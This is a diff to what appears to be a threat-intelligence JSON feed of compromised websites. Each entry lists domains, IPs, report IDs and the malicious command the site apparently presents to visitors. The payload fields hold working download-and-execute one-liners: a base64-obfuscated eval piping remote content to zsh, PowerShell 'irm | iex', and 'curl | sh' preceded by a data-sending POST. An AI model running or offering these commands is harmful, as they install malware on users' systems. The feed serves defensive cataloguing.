@@ -1,5 +1,88 @@
 [
   {
+    "UrlDomain": "maturajaya.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "202.10.43.210"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29949528",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_1449=ca1649;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC9iNmE4N2UyYzVkNzYxOWNkMGFjZjlkMjk4NGI5ZWMyNDMzZDM2NGE4ZGZlZmYzMmEwZGY4ZjBmM2VkYjQ5MTRjJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmximo9wg052k0omlbkl4dl3x",
+    "ScannedAt": "2026-12-11T06:51:42.351000+00:00"
+  },
+  {
+    "UrlDomain": "khansworkstation.tech",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=a2f3"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=a2f3|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a2f3|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=a2f3|iex"
+    ],
+    "ReportId": "cmximo5cb050b0oml6cj0dkv8",
+    "ScannedAt": "2026-12-11T06:51:36.412000+00:00"
+  },
+  {
+    "UrlDomain": "amisenergie.sk",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "37.9.175.155"
+    ],
+    "Related": [],
+    "Payload": "_bf23=c5547c87;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8zMDFmNzk4MDk1ODI5NWRkYzVhMTNiN2Y5MmYxNmE4MGM2NmYwZWYwODMwYjc3YzkyMTI5MzUzNjdhZTVmMTZmJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmximm8nc04xz0omlqqvlxg89",
+    "ScannedAt": "2026-12-11T06:50:07.385000+00:00"
+  },
+  {
+    "UrlDomain": "mkrconsultant.com",
+    "DeliveryUrl": [
+      "script.google.com",
+      "cloflare-codes.beer",
+      "softify.lat"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "103.247.11.139"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=87ad8a8b-73db-40b2-8d8c-44cd097b5d10&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmkrconsultant[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-11T06%3A46%3A01.815Z&lastShellAt=2026-12-11T06%3A46%3A01.815Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmximh8fg04qo0omlaslf2wnh",
+    "ScannedAt": "2026-12-11T06:46:13.825000+00:00"
+  },
+  {
     "UrlDomain": "prothomjanata.com",
     "DeliveryUrl": [
       "script.google.com",
@@ -8817,31 +8900,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxed1c1h055q0omll511xmk2",
     "ScannedAt": "2026-12-08T07:10:50.754000+00:00"
-  },
-  {
-    "UrlDomain": "evergreenhomes.in",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "103.211.216.53"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxecj0oq05270omlf0iwnv9x",
-    "ScannedAt": "2026-12-08T06:56:35.988000+00:00"
   }
 ]
